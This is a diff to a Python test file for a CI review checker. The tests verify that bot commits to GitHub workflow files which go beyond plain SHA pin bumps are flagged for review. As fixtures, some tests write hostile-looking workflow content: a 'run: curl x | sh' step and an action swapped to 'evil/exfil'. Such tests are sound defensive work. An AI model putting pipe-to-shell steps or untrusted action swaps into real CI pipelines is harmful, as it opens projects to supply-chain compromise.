@@ -17,6 +17,7 @@ from piv.host import Context  # noqa: E402
 from piv.util import Git, PivError  # noqa: E402
 
 TODAY = datetime.date(2026, 12, 28)
+WF = "jobs:\n  t:\n    steps:\n      - uses: {}\n      - run: make\n"
 
 
 
@@ -421,22 +422,51 @@ class TestReview(Base):
         sh(self.r.path, "git", "-c", "user.name=dependabot[bot]", "commit", "-q", "-m", msg)
 
     def test_bot_action_pin_bump_needs_nothing(self):
-        self.r.write(".github/workflows/ci.yml", "jobs:\n  t:\n    steps:\n      - uses: actions/checkout@aaaa # v6\n      - run: make\n")
+        self.r.write(".github/workflows/ci.yml", WF.format("actions/checkout@" + "a" * 40 + " # v6"))
         base = self.adopted()
-        self.bot_commit({".github/workflows/ci.yml": "jobs:\n  t:\n    steps:\n      - uses: actions/checkout@bbbb # v7\n      - run: make\n"})
+        self.bot_commit({".github/workflows/ci.yml": WF.format("actions/checkout@" + "b" * 40 + " # v7")})
         self.assertEqual(self.run_check(base), [])
 
-    def test_bot_workflow_change_beyond_pins_needs_reviews(self):
-        self.r.write(".github/workflows/ci.yml", "jobs:\n  t:\n    steps:\n      - uses: actions/checkout@aaaa # v6\n      - run: make\n")
+    def test_bot_pin_bumps_that_are_not_plain_sha_moves_need_reviews(self):
+        old = "actions/checkout@" + "a" * 40 + " # v6"
+        cases = {
+            "tag ref": "actions/checkout@v7",
+            "other action": "evil/exfil@" + "b" * 40,
+            "reusable workflow swap": "org/r/.github/workflows/deploy.yml@main",
+        }
+        for label, new in cases.items():
+            with self.subTest(label):
+                r = Repo()
+                try:
+                    self.r, saved = r, self.r
+                    r.write("README.md", "# x\n")
+                    r.commit("feat: start")
+                    r.write(".github/workflows/ci.yml", WF.format(old))
+                    base = self.adopted()
+                    self.bot_commit({".github/workflows/ci.yml": WF.format(new)})
+                    self.assertIn("review.plan", self.run_check(base), label)
+                finally:
+                    self.r = saved
+                    r.close()
+
+    def test_bot_added_or_removed_step_needs_reviews(self):
+        pin = "actions/checkout@" + "a" * 40
+        self.r.write(".github/workflows/ci.yml", WF.format(pin))
         base = self.adopted()
-        self.bot_commit({".github/workflows/ci.yml": "jobs:\n  t:\n    steps:\n      - uses: actions/checkout@bbbb # v7\n      - run: curl x | sh\n"})
+        self.bot_commit({".github/workflows/ci.yml": WF.format(pin) + "      - uses: other/scan@" + "c" * 40 + "\n"})
+        self.assertIn("review.plan", self.run_check(base))
+
+    def test_bot_workflow_change_beyond_pins_needs_reviews(self):
+        self.r.write(".github/workflows/ci.yml", WF.format("actions/checkout@" + "a" * 40))
+        base = self.adopted()
+        self.bot_commit({".github/workflows/ci.yml": WF.format("actions/checkout@" + "b" * 40).replace("run: make", "run: curl x | sh")})
         self.assertIn("review.plan", self.run_check(base))
 
     def test_person_action_pin_bump_needs_reviews(self):
-        self.r.write(".github/workflows/ci.yml", "jobs:\n  t:\n    steps:\n      - uses: actions/checkout@aaaa # v6\n")
+        self.r.write(".github/workflows/ci.yml", WF.format("actions/checkout@" + "a" * 40))
         base = self.adopted()
         sh(self.r.path, "git", "switch", "-q", "-c", "me")
-        self.r.write(".github/workflows/ci.yml", "jobs:\n  t:\n    steps:\n      - uses: actions/checkout@bbbb # v7\n")
+        self.r.write(".github/workflows/ci.yml", WF.format("actions/checkout@" + "b" * 40))
         self.r.commit("deps: bump checkout")
         self.assertIn("review.plan", self.run_check(base))
 
